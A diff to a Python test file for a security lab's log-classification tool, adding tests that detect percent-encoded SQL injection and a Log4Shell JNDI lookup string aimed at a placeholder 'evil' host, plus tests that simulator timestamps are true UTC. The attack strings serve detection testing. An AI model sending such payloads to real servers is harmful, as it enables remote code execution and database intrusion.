@@ -48,9 +48,42 @@ def test_dash_status_and_size_do_not_crash():
 
 
 def test_classify_detects_attack_classes():
-    assert telemetry.classify(telemetry.parse_line(SQLI)) == "SQL Injection"
-    assert telemetry.classify(telemetry.parse_line(XSS)) == "Cross-Site Scripting"
-    assert telemetry.classify(telemetry.parse_line(SCANNER)) == "Automated Scanner"
+    # Labels now come from the soc-platform Sigma rule set (rule titles), not
+    # from a hand-written table. Unlike the IPS's rule names -- which are baked
+    # into every historical ips_events.log line and therefore had to be
+    # preserved verbatim -- labctl's labels are computed at read time from the
+    # target's access log and never persisted, so there is no history to break.
+    # The generated table's ATTACK_CLASSES maps each label to its taxonomy uid.
+    assert telemetry.classify(telemetry.parse_line(SQLI)) == "SQL Injection Attempt"
+    assert telemetry.classify(telemetry.parse_line(XSS)) == "Cross-Site Scripting Attempt"
+    assert telemetry.classify(telemetry.parse_line(SCANNER)) in (
+        "Automated Scanner", "Automated Scanner Payload Signature",
+    )
+
+
+def test_labels_resolve_to_a_taxonomy_class():
+    """Whatever the label, it must map to a known attack class -- otherwise a
+    rule rename silently un-classifies a whole family of detections."""
+    if telemetry.SIGNATURES_SOURCE != "generated":
+        return
+    for label in telemetry.ATTACK_CLASSES:
+        assert telemetry.ATTACK_CLASSES[label]
+
+
+def test_encoded_payloads_are_detected():
+    """Closed in Week 3: classify() normalizes before matching, so a
+    percent-encoded payload no longer sails past the signature table."""
+    encoded = ('198.51.100.23 - - [03/Jul/2026:12:00:05 +0000] '
+               '"GET /s?q=1%27%20OR%20%271%27=%271 HTTP/1.1" 500 244 "-" "Mozilla/5.0"')
+    assert telemetry.classify(telemetry.parse_line(encoded)) is not None
+
+
+def test_log4shell_is_detected():
+    """Also closed in Week 3. labctl had no JNDI signature at all; the rule now
+    compiles from the same Sigma source that feeds the IPS."""
+    jndi = ('198.51.100.23 - - [03/Jul/2026:12:00:05 +0000] '
+            '"GET /?x=${jndi:ldap://evil/a} HTTP/1.1" 200 12 "-" "curl/8"')
+    assert telemetry.classify(telemetry.parse_line(jndi)) is not None
 
 
 def test_classify_returns_none_for_benign():
@@ -78,7 +111,8 @@ def test_aggregate_counts_status_attacks_sources_and_paths():
     assert agg["attack_requests"] == 3
     assert agg["by_status_class"]["2xx"] == 3
     assert agg["by_status_class"]["5xx"] == 1
-    assert agg["by_attack"]["SQL Injection"] == 1
+    sqli_label = telemetry.classify(telemetry.parse_line(SQLI))
+    assert agg["by_attack"][sqli_label] == 1
     assert {a["ip"] for a in agg["top_attackers"]} == {"198.51.100.9", "192.0.2.4", "192.0.2.7"}
     assert agg["top_paths"][0]["requests"] >= 1
 
@@ -101,3 +135,49 @@ def test_aggregate_empty_input():
     assert agg["total_requests"] == 0
     assert agg["timeline"] == []
     assert agg["by_status_class"] == {"2xx": 0, "3xx": 0, "4xx": 0, "5xx": 0, "other": 0}
+
+
+# ---------------------------------------------------------------------------
+# The simulator's timestamps
+# ---------------------------------------------------------------------------
+
+def test_the_simulator_timestamp_is_really_utc():
+    """It is labelled +0000, so the fields have to BE UTC.
+
+    This used to split the epoch with `time.localtime()` and then write
+    `+0000` after it, under a comment claiming that made the format
+    timezone-independent. It was the opposite: every line claimed a UTC time
+    that was actually local, so on a machine at UTC-8 each event landed in
+    the SIEM eight hours in the past and `soc-ingest health` called a sensor
+    that was receiving traffic "stale". Nothing errored.
+
+    Asserted against `gmtime` rather than against a fixed string, so the test
+    does not depend on the machine's zone -- which is the whole point.
+    """
+    import time
+
+    from tools.lab_traffic_simulator import _apache_timestamp
+
+    epoch = 1796871939.0
+    expected = time.strftime("%d/%b/%Y:%H:%M:%S +0000", time.gmtime(epoch))
+    assert _apache_timestamp(epoch) == expected
+
+
+def test_the_simulator_timestamp_round_trips_through_the_parser():
+    """End to end: what the simulator writes must parse back to the instant
+    it was given. A local/UTC mislabel is invisible at the string level and
+    obvious here."""
+    import time
+
+    from labctl.telemetry import parse_line
+    from tools.lab_traffic_simulator import _apache_timestamp
+
+    epoch = 1796871939.0
+    line = (f'192.0.2.10 - - [{_apache_timestamp(epoch)}] '
+            f'"GET /index.php HTTP/1.1" 200 120 "-" "curl/8"')
+    event = parse_line(line)
+    assert event is not None
+    # Within a second: the format has no sub-second field.
+    assert abs(event["epoch"] - epoch) < 1, (
+        f'parsed {event["epoch"]} for an event written at {epoch}'
+    )
